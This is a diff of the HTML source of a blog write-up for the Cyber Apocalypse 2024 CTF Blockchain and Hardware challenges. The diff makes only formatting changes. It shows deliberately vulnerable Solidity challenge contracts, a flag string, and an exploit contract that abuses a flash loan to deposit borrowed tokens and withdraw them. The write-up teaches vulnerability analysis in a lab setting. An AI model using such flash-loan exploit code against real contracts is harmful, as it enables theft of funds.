@@ -5,27 +5,27 @@
         <meta name="viewport" content="width=device-width, initial-scale=1">
         <meta name="robots" content="noodp" />
         <title>Cyber Apocalypse 2024: Blockchain &amp; Hardware - Chovid99&#39;s Blog</title><meta name="Description" content="Security&#39;s blog made by Chovid99">
-  <meta name="twitter:card" content="summary_large_image">
-  <meta name="twitter:image" content="https://chovid99.github.io/C99-web-card.png">
-  <meta name="twitter:title" content="Cyber Apocalypse 2024: Blockchain & Hardware">
-  <meta name="twitter:description" content="Writeup for Blockchain &amp; Hardware challenges in Cyber Apocalypse 2024 by Chovid99">
-      <meta name="twitter:site" content="@Chovid99">
+	<meta name="twitter:card" content="summary_large_image">
+	<meta name="twitter:image" content="https://chovid99.github.io/C99-web-card.png">
+	<meta name="twitter:title" content="Cyber Apocalypse 2024: Blockchain &amp; Hardware">
+	<meta name="twitter:description" content="Writeup for Blockchain &amp; Hardware challenges in Cyber Apocalypse 2024 by Chovid99">
+			<meta name="twitter:site" content="@Chovid99">
 <meta property="og:url" content="https://chovid99.github.io/posts/cyber-apocalypse-2024-blockchain-hardware/">
-  <meta property="og:site_name" content="Chovid99&#39;s Blog">
-  <meta property="og:title" content="Cyber Apocalypse 2024: Blockchain & Hardware">
-  <meta property="og:description" content="Writeup for Blockchain &amp; Hardware challenges in Cyber Apocalypse 2024 by Chovid99">
-  <meta property="og:locale" content="en">
-  <meta property="og:type" content="article">
-    <meta property="article:section" content="posts">
-    <meta property="article:published_time" content="2024-03-14T20:00:00+07:00">
-    <meta property="article:modified_time" content="2024-03-14T22:46:00+07:00">
-    <meta property="article:tag" content="Writeup">
-    <meta property="article:tag" content="Cyber Apocalypse">
-    <meta property="article:tag" content="Htb">
-    <meta property="article:tag" content="Blockchain">
-    <meta property="article:tag" content="Flash Loan">
-    <meta property="article:tag" content="Hardware">
-    <meta property="og:image" content="https://chovid99.github.io/C99-web-card.png">
+	<meta property="og:site_name" content="Chovid99&#39;s Blog">
+	<meta property="og:title" content="Cyber Apocalypse 2024: Blockchain &amp; Hardware">
+	<meta property="og:description" content="Writeup for Blockchain &amp; Hardware challenges in Cyber Apocalypse 2024 by Chovid99">
+	<meta property="og:locale" content="en">
+	<meta property="og:type" content="article">
+		<meta property="article:section" content="posts">
+		<meta property="article:published_time" content="2024-03-14T20:00:00+07:00">
+		<meta property="article:modified_time" content="2024-03-14T22:46:00+07:00">
+		<meta property="article:tag" content="Writeup">
+		<meta property="article:tag" content="Cyber Apocalypse">
+		<meta property="article:tag" content="Htb">
+		<meta property="article:tag" content="Blockchain">
+		<meta property="article:tag" content="Flash Loan">
+		<meta property="article:tag" content="Hardware">
+		<meta property="og:image" content="https://chovid99.github.io/C99-web-card.png">
 <meta name="application-name" content="Chovid99&#39;s Blog">
 <meta name="apple-mobile-web-app-title" content="Chovid99&#39;s Blog"><meta name="theme-color" content="#ffffff"><meta name="msapplication-TileColor" content="#da532c"><link rel="shortcut icon" type="image/x-icon" href="/favicon.ico" />
         <link rel="icon" type="image/png" sizes="32x32" href="/favicon-32x32.png">
@@ -84,7 +84,7 @@
                 <div class="container"><div class="toc" id="toc-auto">
             <h2 class="toc-title">Contents</h2>
             <div class="toc-content" id="toc-content-auto"></div>
-        </div><article class="page single"><h1 class="single-title animate__animated animate__flipInX">Cyber Apocalypse 2024: Blockchain & Hardware</h1><div class="post-meta">
+        </div><article class="page single"><h1 class="single-title animate__animated animate__flipInX">Cyber Apocalypse 2024: Blockchain &amp; Hardware</h1><div class="post-meta">
             <div class="post-meta-line">
                 </div>
             <div class="post-meta-line"><i class="far fa-calendar-alt fa-fw" aria-hidden="true"></i>&nbsp;<time datetime="Mar 14, 2024">Mar 14, 2024</time>&nbsp;<i class="fas fa-pencil-alt fa-fw" aria-hidden="true"></i>&nbsp;8012 words&nbsp;
@@ -220,7 +220,7 @@
 </span></code></pre></td>
 <td class="lntd">
 <pre tabindex="0" class="chroma"><code class="language-solidity" data-lang="solidity"><span class="line"><span class="cl"><span class="c1">// SPDX-License-Identifier: UNLICENSED
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="k">pragma solidity</span> <span class="o">^</span><span class="mi">0</span><span class="p">.</span><span class="mi">8</span><span class="p">.</span><span class="mi">13</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl"><span class="k">pragma solidity</span> <span class="o">^</span><span class="mi">0</span><span class="p">.</span><span class="mi">8</span><span class="p">.</span><span class="mi">13</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="kn">import</span> <span class="p">{</span><span class="n">LoanPool</span><span class="p">}</span> <span class="k">from</span> <span class="s">&#34;./LoanPool.sol&#34;</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl"><span class="kn">import</span> <span class="p">{</span><span class="n">Token</span><span class="p">}</span> <span class="k">from</span> <span class="s">&#34;./Token.sol&#34;</span><span class="p">;</span>
@@ -311,12 +311,12 @@
 </span></code></pre></td>
 <td class="lntd">
 <pre tabindex="0" class="chroma"><code class="language-solidity" data-lang="solidity"><span class="line"><span class="cl"><span class="c1">// SPDX-License-Identifier: UNLICENSED
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="k">pragma solidity</span> <span class="o">^</span><span class="mi">0</span><span class="p">.</span><span class="mi">8</span><span class="p">.</span><span class="mi">13</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl"><span class="k">pragma solidity</span> <span class="o">^</span><span class="mi">0</span><span class="p">.</span><span class="mi">8</span><span class="p">.</span><span class="mi">13</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="kn">import</span> <span class="p">{</span><span class="n">Events</span><span class="p">}</span> <span class="k">from</span> <span class="s">&#34;./Events.sol&#34;</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// HTB{7H1nk_r0Und1ng_D1reC710N_7W1Ce}
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="kd">contract</span> <span class="nc">Token</span> <span class="k">is</span> <span class="n">Events</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl"><span class="kd">contract</span> <span class="nc">Token</span> <span class="k">is</span> <span class="n">Events</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="kt">string</span> <span class="k">public</span> <span class="nb">name</span> <span class="o">=</span> <span class="s">&#34;Token&#34;</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="kt">string</span> <span class="k">public</span> <span class="n">symbol</span> <span class="o">=</span> <span class="s">&#34;Tok&#34;</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="kt">uint8</span> <span class="k">public</span> <span class="k">immutable</span> <span class="n">decimals</span> <span class="o">=</span> <span class="mi">18</span><span class="p">;</span>
@@ -530,7 +530,7 @@
 </span></code></pre></td>
 <td class="lntd">
 <pre tabindex="0" class="chroma"><code class="language-solidity" data-lang="solidity"><span class="line"><span class="cl"><span class="c1">// SPDX-License-Identifier: UNLICENSED
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="k">pragma solidity</span> <span class="o">^</span><span class="mi">0</span><span class="p">.</span><span class="mi">8</span><span class="p">.</span><span class="mi">13</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl"><span class="k">pragma solidity</span> <span class="o">^</span><span class="mi">0</span><span class="p">.</span><span class="mi">8</span><span class="p">.</span><span class="mi">13</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="kn">import</span> <span class="p">{</span><span class="n">FixedMathLib</span><span class="p">}</span> <span class="k">from</span> <span class="s">&#34;./FixedPointMath.sol&#34;</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl"><span class="kn">import</span> <span class="s">&#34;./Errors.sol&#34;</span><span class="p">;</span>
@@ -604,7 +604,7 @@
 </span></span><span class="line"><span class="cl">    <span class="p">}</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Flash loan EIP
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="kd">function</span> <span class="nf">maxFlashLoan</span><span class="p">(</span><span class="kt">address</span> <span class="n">token</span><span class="p">)</span> <span class="k">external</span> <span class="k">view</span> <span class="k">returns</span> <span class="p">(</span><span class="kt">uint256</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl">    <span class="kd">function</span> <span class="nf">maxFlashLoan</span><span class="p">(</span><span class="kt">address</span> <span class="n">token</span><span class="p">)</span> <span class="k">external</span> <span class="k">view</span> <span class="k">returns</span> <span class="p">(</span><span class="kt">uint256</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">        <span class="k">if</span> <span class="p">(</span><span class="n">token</span> <span class="o">!=</span> <span class="n">underlying</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">            <span class="nb">revert</span> <span class="n">NotSupported</span><span class="p">(</span><span class="n">token</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">        <span class="p">}</span>
@@ -648,7 +648,7 @@
 </span></span><span class="line"><span class="cl">            <span class="nb">revert</span> <span class="n">LoanNotRepaid</span><span class="p">();</span>
 </span></span><span class="line"><span class="cl">        <span class="p">}</span>
 </span></span><span class="line"><span class="cl">        <span class="c1">// The fee is `fee`, but the user may have sent more.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="kt">uint256</span> <span class="n">interest</span> <span class="o">=</span> <span class="n">_balanceAfter</span> <span class="o">-</span> <span class="n">_balanceBefore</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl">        <span class="kt">uint256</span> <span class="n">interest</span> <span class="o">=</span> <span class="n">_balanceAfter</span> <span class="o">-</span> <span class="n">_balanceBefore</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">        <span class="n">_updateFeePerShare</span><span class="p">(</span><span class="n">interest</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">        <span class="n">emit</span> <span class="n">FlashLoanSuccessful</span><span class="p">(</span><span class="kt">address</span><span class="p">(</span><span class="n">receiver</span><span class="p">),</span> <span class="nb">msg</span><span class="p">.</span><span class="nb">sender</span><span class="p">,</span> <span class="n">token</span><span class="p">,</span> <span class="n">amount</span><span class="p">,</span> <span class="n">_fee</span><span class="p">);</span>
@@ -656,7 +656,7 @@
 </span></span><span class="line"><span class="cl">    <span class="p">}</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Private methods
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="kd">function</span> <span class="nf">_mint</span><span class="p">(</span><span class="kt">address</span> <span class="n">to</span><span class="p">,</span> <span class="kt">uint256</span> <span class="n">amount</span><span class="p">)</span> <span class="k">private</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl">    <span class="kd">function</span> <span class="nf">_mint</span><span class="p">(</span><span class="kt">address</span> <span class="n">to</span><span class="p">,</span> <span class="kt">uint256</span> <span class="n">amount</span><span class="p">)</span> <span class="k">private</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">        <span class="n">totalSupply</span> <span class="o">+=</span> <span class="n">amount</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">        <span class="n">userRecords</span><span class="p">[</span><span class="n">to</span><span class="p">].</span><span class="nb">balance</span> <span class="o">+=</span> <span class="n">amount</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
@@ -676,7 +676,7 @@
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="kd">function</span> <span class="nf">_computeFee</span><span class="p">(</span><span class="kt">uint256</span> <span class="n">amount</span><span class="p">)</span> <span class="k">private</span> <span class="k">pure</span> <span class="k">returns</span> <span class="p">(</span><span class="kt">uint256</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">        <span class="c1">// 0.05% fee
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="k">return</span> <span class="n">amount</span><span class="p">.</span><span class="n">fixedMulCeil</span><span class="p">(</span><span class="mi">5</span> <span class="o">*</span> <span class="n">BONE</span> <span class="o">/</span> <span class="mi">10</span><span class="n">_000</span><span class="p">,</span> <span class="n">BONE</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">        <span class="k">return</span> <span class="n">amount</span><span class="p">.</span><span class="n">fixedMulCeil</span><span class="p">(</span><span class="mi">5</span> <span class="o">*</span> <span class="n">BONE</span> <span class="o">/</span> <span class="mi">10</span><span class="n">_000</span><span class="p">,</span> <span class="n">BONE</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="p">}</span>
 </span></span><span class="line"><span class="cl"><span class="p">}</span>
 </span></span></code></pre></td></tr></table>
@@ -755,7 +755,7 @@
 </span></code></pre></td>
 <td class="lntd">
 <pre tabindex="0" class="chroma"><code class="language-solidity" data-lang="solidity"><span class="line"><span class="cl"><span class="c1">// SPDX-License-Identifier: UNLICENSED
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="k">pragma solidity</span> <span class="o">^</span><span class="mi">0</span><span class="p">.</span><span class="mi">8</span><span class="p">.</span><span class="mi">13</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl"><span class="k">pragma solidity</span> <span class="o">^</span><span class="mi">0</span><span class="p">.</span><span class="mi">8</span><span class="p">.</span><span class="mi">13</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="kn">import</span> <span class="p">{</span><span class="n">FixedMathLib</span><span class="p">}</span> <span class="k">from</span> <span class="s">&#34;./FixedPointMath.sol&#34;</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl"><span class="kn">import</span> <span class="s">&#34;./Errors.sol&#34;</span><span class="p">;</span>
@@ -779,20 +779,20 @@
 </span></span><span class="line"><span class="cl">        <span class="nb">require</span><span class="p">(</span><span class="n">TOKEN</span><span class="p">.</span><span class="n">balanceOf</span><span class="p">(</span><span class="kt">address</span><span class="p">(</span><span class="nb">this</span><span class="p">))</span> <span class="o">==</span> <span class="mi">1</span> <span class="kc">ether</span><span class="p">,</span> <span class="s">&#34;AAA&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">        <span class="c1">// Trigger flashLoan, later give back the loaned money via deposit
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="n">TARGET</span><span class="p">.</span><span class="n">flashLoan</span><span class="p">(</span><span class="n">IERC3156FlashBorrower</span><span class="p">(</span><span class="kt">address</span><span class="p">(</span><span class="nb">this</span><span class="p">)),</span> <span class="kt">address</span><span class="p">(</span><span class="n">TOKEN</span><span class="p">),</span> <span class="mi">10</span> <span class="kc">ether</span><span class="p">,</span> <span class="kt">bytes</span><span class="p">(</span><span class="s">&#34;&#34;</span><span class="p">));</span>
+</span></span></span><span class="line"><span class="cl">        <span class="n">TARGET</span><span class="p">.</span><span class="n">flashLoan</span><span class="p">(</span><span class="n">IERC3156FlashBorrower</span><span class="p">(</span><span class="kt">address</span><span class="p">(</span><span class="nb">this</span><span class="p">)),</span> <span class="kt">address</span><span class="p">(</span><span class="n">TOKEN</span><span class="p">),</span> <span class="mi">10</span> <span class="kc">ether</span><span class="p">,</span> <span class="kt">bytes</span><span class="p">(</span><span class="s">&#34;&#34;</span><span class="p">));</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">        <span class="c1">// Now, we can easily withdraw and get free money :)
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="n">TARGET</span><span class="p">.</span><span class="n">withdraw</span><span class="p">(</span><span class="mi">10</span> <span class="kc">ether</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">        <span class="n">TARGET</span><span class="p">.</span><span class="n">withdraw</span><span class="p">(</span><span class="mi">10</span> <span class="kc">ether</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="p">}</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="kd">function</span> <span class="nf">onFlashLoan</span><span class="p">(</span><span class="kt">address</span> <span class="n">initiator</span><span class="p">,</span> <span class="kt">address</span> <span class="n">token</span><span class="p">,</span> <span class="kt">uint256</span> <span class="n">amount</span><span class="p">,</span> <span class="kt">uint256</span> <span class="n">fee</span><span class="p">,</span> <span class="kt">bytes</span> <span class="n">calldata</span> <span class="nb">data</span><span class="p">)</span> <span class="k">external</span> <span class="k">returns</span> <span class="p">(</span><span class="kt">bytes32</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">        <span class="c1">// At this stage, we already have the loaned money
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="c1">// Deposit it back to the pool
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="n">TOKEN</span><span class="p">.</span><span class="n">approve</span><span class="p">(</span><span class="kt">address</span><span class="p">(</span><span class="n">TARGET</span><span class="p">),</span> <span class="nb">type</span><span class="p">(</span><span class="nc">uint256</span><span class="p">).</span><span class="nb">max</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">        <span class="c1">// Deposit it back to the pool
+</span></span></span><span class="line"><span class="cl">        <span class="n">TOKEN</span><span class="p">.</span><span class="n">approve</span><span class="p">(</span><span class="kt">address</span><span class="p">(</span><span class="n">TARGET</span><span class="p">),</span> <span class="nb">type</span><span class="p">(</span><span class="nc">uint256</span><span class="p">).</span><span class="nb">max</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">        <span class="n">TARGET</span><span class="p">.</span><span class="n">deposit</span><span class="p">(</span><span class="n">amount</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">        <span class="c1">// Transfer the fee
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="n">TOKEN</span><span class="p">.</span><span class="nb">transfer</span><span class="p">(</span><span class="kt">address</span><span class="p">(</span><span class="n">TARGET</span><span class="p">),</span> <span class="n">fee</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">        <span class="n">TOKEN</span><span class="p">.</span><span class="nb">transfer</span><span class="p">(</span><span class="kt">address</span><span class="p">(</span><span class="n">TARGET</span><span class="p">),</span> <span class="n">fee</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">        <span class="k">return</span> <span class="nb">keccak256</span><span class="p">(</span><span class="s">&#34;ERC3156FlashBorrower.onFlashLoan&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="p">}</span>
 </span></span><span class="line"><span class="cl"><span class="p">}</span>
@@ -936,7 +936,7 @@ NOTE: Network is regtest, check connection info in the handler first.</div>
 </span></code></pre></td>
 <td class="lntd">
 <pre tabindex="0" class="chroma"><code class="language-solidity" data-lang="solidity"><span class="line"><span class="cl"><span class="c1">// SPDX-License-Identifier: UNLICENSED
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="k">pragma solidity</span> <span class="mi">0</span><span class="p">.</span><span class="mi">7</span><span class="p">.</span><span class="mi">6</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl"><span class="k">pragma solidity</span> <span class="mi">0</span><span class="p">.</span><span class="mi">7</span><span class="p">.</span><span class="mi">6</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="kn">import</span> <span class="p">{</span><span class="n">LuckyFaucet</span><span class="p">}</span> <span class="k">from</span> <span class="s">&#34;./LuckyFaucet.sol&#34;</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
@@ -994,7 +994,7 @@ NOTE: Network is regtest, check connection info in the handler first.</div>
 </span></code></pre></td>
 <td class="lntd">
 <pre tabindex="0" class="chroma"><code class="language-solidity" data-lang="solidity"><span class="line"><span class="cl"><span class="c1">// SPDX-License-Identifier: MIT
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="k">pragma solidity</span> <span class="mi">0</span><span class="p">.</span><span class="mi">7</span><span class="p">.</span><span class="mi">6</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl"><span class="k">pragma solidity</span> <span class="mi">0</span><span class="p">.</span><span class="mi">7</span><span class="p">.</span><span class="mi">6</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="kd">contract</span> <span class="nc">LuckyFaucet</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="kt">int64</span> <span class="k">public</span> <span class="n">upperBound</span><span class="p">;</span>
@@ -1002,7 +1002,7 @@ NOTE: Network is regtest, check connection info in the handler first.</div>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="kd">constructor</span><span class="p">()</span> <span class="k">payable</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">        <span class="c1">// start with 50M-100M wei Range until player changes it
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="n">upperBound</span> <span class="o">=</span> <span class="mi">100</span><span class="n">_000_000</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl">        <span class="n">upperBound</span> <span class="o">=</span> <span class="mi">100</span><span class="n">_000_000</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">        <span class="n">lowerBound</span> <span class="o">=</span>  <span class="mi">50</span><span class="n">_000_000</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="p">}</span>
 </span></span><span class="line"><span class="cl">
@@ -1011,16 +1011,16 @@ NOTE: Network is regtest, check connection info in the handler first.</div>
 </span></span><span class="line"><span class="cl">        <span class="nb">require</span><span class="p">(</span><span class="n">_newLowerBound</span> <span class="o">&lt;=</span>  <span class="mi">50</span><span class="n">_000_000</span><span class="p">,</span>  <span class="s">&#34;50M wei is the max lowerBound sry&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">        <span class="nb">require</span><span class="p">(</span><span class="n">_newLowerBound</span> <span class="o">&lt;=</span> <span class="n">_newUpperBound</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">        <span class="c1">// why? because if you don&#39;t need this much, pls lower the upper bound :)
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="c1">// we don&#39;t have infinite money glitch.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="n">upperBound</span> <span class="o">=</span> <span class="n">_newUpperBound</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl">        <span class="c1">// we don&#39;t have infinite money glitch.
+</span></span></span><span class="line"><span class="cl">        <span class="n">upperBound</span> <span class="o">=</span> <span class="n">_newUpperBound</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">        <span class="n">lowerBound</span> <span class="o">=</span> <span class="n">_newLowerBound</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="p">}</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="kd">function</span> <span class="nf">sendRandomETH</span><span class="p">()</span> <span class="k">public</span> <span class="k">returns</span> <span class="p">(</span><span class="kt">bool</span><span class="p">,</span> <span class="kt">uint64</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">        <span class="kt">int256</span> <span class="n">randomInt</span> <span class="o">=</span> <span class="kt">int256</span><span class="p">(</span><span class="nb">blockhash</span><span class="p">(</span><span class="nb">block</span><span class="p">.</span><span class="nb">number</span> <span class="o">-</span> <span class="mi">1</span><span class="p">));</span> <span class="c1">// &#34;but it&#39;s not actually random 🤓&#34;
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="c1">// we can safely cast to uint64 since we&#39;ll never 
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="c1">// have to worry about sending more than 2**64 - 1 wei 
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="kt">uint64</span> <span class="n">amountToSend</span> <span class="o">=</span> <span class="kt">uint64</span><span class="p">(</span><span class="n">randomInt</span> <span class="o">%</span> <span class="p">(</span><span class="n">upperBound</span> <span class="o">-</span> <span class="n">lowerBound</span> <span class="o">+</span> <span class="mi">1</span><span class="p">)</span> <span class="o">+</span> <span class="n">lowerBound</span><span class="p">);</span> 
+</span></span></span><span class="line"><span class="cl">        <span class="c1">// we can safely cast to uint64 since we&#39;ll never 
+</span></span></span><span class="line"><span class="cl">        <span class="c1">// have to worry about sending more than 2**64 - 1 wei 
+</span></span></span><span class="line"><span class="cl">        <span class="kt">uint64</span> <span class="n">amountToSend</span> <span class="o">=</span> <span class="kt">uint64</span><span class="p">(</span><span class="n">randomInt</span> <span class="o">%</span> <span class="p">(</span><span class="n">upperBound</span> <span class="o">-</span> <span class="n">lowerBound</span> <span class="o">+</span> <span class="mi">1</span><span class="p">)</span> <span class="o">+</span> <span class="n">lowerBound</span><span class="p">);</span> 
 </span></span><span class="line"><span class="cl">        <span class="kt">bool</span> <span class="n">sent</span> <span class="o">=</span> <span class="nb">msg</span><span class="p">.</span><span class="nb">sender</span><span class="p">.</span><span class="nb">send</span><span class="p">(</span><span class="n">amountToSend</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">        <span class="k">return</span> <span class="p">(</span><span class="n">sent</span><span class="p">,</span> <span class="n">amountToSend</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="p">}</span>
@@ -1123,12 +1123,12 @@ NOTE: Network is regtest, check connection info in the handler first.</div>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="kd">constructor</span><span class="p">()</span> <span class="k">payable</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">        <span class="c1">// i need more bullets
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="p">}</span>
+</span></span></span><span class="line"><span class="cl">    <span class="p">}</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="kd">function</span> <span class="nf">pullTrigger</span><span class="p">()</span> <span class="k">public</span> <span class="k">returns</span> <span class="p">(</span><span class="kt">string</span> <span class="k">memory</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">        <span class="k">if</span> <span class="p">(</span><span class="kt">uint256</span><span class="p">(</span><span class="nb">blockhash</span><span class="p">(</span><span class="nb">block</span><span class="p">.</span><span class="nb">number</span> <span class="o">-</span> <span class="mi">1</span><span class="p">))</span> <span class="o">%</span> <span class="mi">10</span> <span class="o">==</span> <span class="mi">7</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">            <span class="nb">selfdestruct</span><span class="p">(</span><span class="k">payable</span><span class="p">(</span><span class="nb">msg</span><span class="p">.</span><span class="nb">sender</span><span class="p">));</span> <span class="c1">// 💀
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="p">}</span> <span class="k">else</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl">        <span class="p">}</span> <span class="k">else</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">		<span class="k">return</span> <span class="s">&#34;im SAFU ... for now&#34;</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">	    <span class="p">}</span>
 </span></span><span class="line"><span class="cl">    <span class="p">}</span>
@@ -1412,32 +1412,32 @@ NOTE: Network is regtest, check connection info in the handler first.</div>
 </span></span></span><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&lt;string.h&gt;</span><span class="cp">
 </span></span></span><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&lt;wiringPiSPI.h&gt;</span><span class="cp">
 </span></span></span><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&#34;W25Q128.h&#34; // Our custom chip is compatible with the original W25Q128XX design</span><span class="cp">
-</span></span></span><span class="line"><span class="cl"><span class="cp"></span>
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="cp">#define SPI_CHANNEL 0 </span><span class="c1">// /dev/spidev0.0
 </span></span></span><span class="line"><span class="cl"><span class="c1">//#define SPI_CHANNEL 1 // /dev/spidev0.1
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="cp">#define CRC_SIZE 4 </span><span class="c1">// Size of the CRC data in bytes
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="cp">#define KEY_SIZE 12 </span><span class="c1">// Size of the key
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>
+</span></span></span><span class="line"><span class="cl"><span class="cp">#define KEY_SIZE 12 </span><span class="c1">// Size of the key
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// SmartLockEvent structure definition
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="k">typedef</span> <span class="k">struct</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl"><span class="k">typedef</span> <span class="k">struct</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="kt">uint32_t</span> <span class="n">timestamp</span><span class="p">;</span>   <span class="c1">// Timestamp of the event
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="kt">uint8_t</span> <span class="n">eventType</span><span class="p">;</span>    <span class="c1">// Numeric code for type of event // 0 to 255 (0xFF)
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="kt">uint16_t</span> <span class="n">userId</span><span class="p">;</span>      <span class="c1">// Numeric user identifier // 0 t0 65535 (0xFFFF)
